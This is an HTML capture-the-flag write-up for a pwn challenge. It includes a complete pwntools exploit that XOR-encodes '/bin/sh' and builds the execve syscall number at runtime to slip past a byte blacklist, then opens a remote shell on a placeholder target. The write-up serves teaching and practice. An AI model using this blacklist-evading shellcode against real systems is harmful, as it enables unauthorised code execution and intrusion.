@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>PWN Easy – Execute | Writeup</title>
+    <style>
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background-color: #f5f7fa;
+            color: #1e1e1e;
+            line-height: 1.6;
+            margin: 40px;
+        }
+
+        h1, h2, h3 {
+            color: #2c3e50;
+        }
+
+        pre {
+            background-color: #ffffff;
+            border: 1px solid #dcdcdc;
+            border-radius: 6px;
+            padding: 15px;
+            overflow-x: auto;
+        }
+
+        code {
+            font-family: "Fira Code", monospace;
+            font-size: 14px;
+        }
+
+        .section {
+            margin-bottom: 40px;
+        }
+
+        .note {
+            background-color: #eaf2ff;
+            border-left: 5px solid #3b82f6;
+            padding: 10px 15px;
+            margin: 20px 0;
+        }
+    </style>
+</head>
+<body>
+
+<h1>PWN Easy – Execute</h1>
+<p><strong>Category:</strong> PWN</p>
+<p><strong>Difficulty:</strong> Easy</p>
+
+<div class="section">
+    <h2>1. Vulnerable Program Analysis</h2>
+
+    <p>
+        The program reads up to 60 bytes into a stack buffer and then
+        <strong>executes this buffer as a function</strong>.
+        Before execution, it checks the input against a blacklist.
+    </p>
+
+    <pre><code>
+char buf[62];
+char blacklist[] = "\x3b\x54\x62\x69\x6e\x73\x68\xf6\xd2\xc0\x5f\xc9\x66\x6c\x61\x67";
+    </code></pre>
+
+    <p>
+        If any byte from our payload matches a byte from the blacklist,
+        the program exits.
+    </p>
+
+    <div class="note">
+        ⚠️ Important: byte <code>0x3b</code> is the syscall number for <code>execve</code>,
+        and bytes for <code>/bin/sh</code> are also blacklisted.
+    </div>
+</div>
+
+<div class="section">
+    <h2>2. Exploitation Idea</h2>
+
+    <ul>
+        <li>We cannot send <code>/bin/sh</code> directly</li>
+        <li>We cannot use syscall number <code>0x3b</code> directly</li>
+        <li>But we <strong>can build them at runtime</strong></li>
+    </ul>
+
+    <p>
+        Solution:
+    </p>
+
+    <ul>
+        <li>XOR-encode <code>/bin/sh</code></li>
+        <li>Decode it in registers</li>
+        <li>Generate <code>0x3b</code> by subtracting from <code>0x3c</code></li>
+        <li>Call <code>syscall</code></li>
+    </ul>
+</div>
+
+<div class="section">
+    <h2>3. Exploit Code (Pwntools)</h2>
+
+    <pre><code>
+from pwn import *
+
+# Set target architecture
+context.arch = "amd64"
+
+# Blacklisted bytes copied from the binary
+blacklist = b"\x3b\x54\x62\x69\x6e\x73\x68\xf6\xd2\xc0\x5f\xc9\x66\x6c\x61\x67"
+
+def obfuscate():
+    # Original string "/bin/sh\\x00" as 64-bit value
+    val = u64(b"/bin/sh\x00")
+
+    # Try different XOR masks (1 byte repeated)
+    for m in range(1, 256):
+        mask = m * 0x0101010101010101
+        encoded = val ^ mask
+
+        shellcode = asm(f"""
+            mov rax, {hex(encoded)}     ; encoded "/bin/sh"
+            mov rbx, {hex(mask)}        ; XOR mask
+            xor rax, rbx                ; decode string
+            push rax                    ; push "/bin/sh"
+            mov rdi, rsp                ; rdi = pointer to string
+
+            push 0
+            pop rsi                     ; rsi = NULL
+            push 0
+            pop rdx                     ; rdx = NULL
+
+            push 0x3c
+            pop rax                     ; rax = 60
+            sub al, 1                   ; rax = 59 (execve)
+
+            syscall
+        """)
+
+        # Check that shellcode contains no blacklisted bytes
+        if not any(b in blacklist for b in shellcode):
+            return shellcode
+
+    return None
+
+
+shellcode = obfuscate()
+
+if shellcode:
+    io = remote("TARGET_IP", TARGET_PORT)
+    io.recvuntil(b"everything\n")
+    io.send(shellcode)
+    io.interactive()
+else:
+    print("Failed to generate valid shellcode")
+    </code></pre>
+</div>
+
+<div class="section">
+    <h2>4. Result</h2>
+
+    <p>
+        After sending the shellcode, we successfully get a shell:
+    </p>
+
+    <pre><code>
+$ ls
+flag.txt
+$ cat flag.txt
+FLAG{...}
+    </code></pre>
+
+    <div class="note">
+        ✅ Blacklist bypassed  
+        ✅ Shell obtained  
+        ✅ Flag captured
+    </div>
+</div>
+
+<h2>5. Conclusion</h2>
+
+<p>
+    This challenge demonstrates that blacklist-based protections are weak.
+    If code execution is allowed, attackers can reconstruct forbidden values
+    dynamically and bypass filters.
+</p>
+
+<p>
+    XOR-based obfuscation is a simple yet powerful technique for shellcode evasion.
+</p>
+
+</body>
+</html>
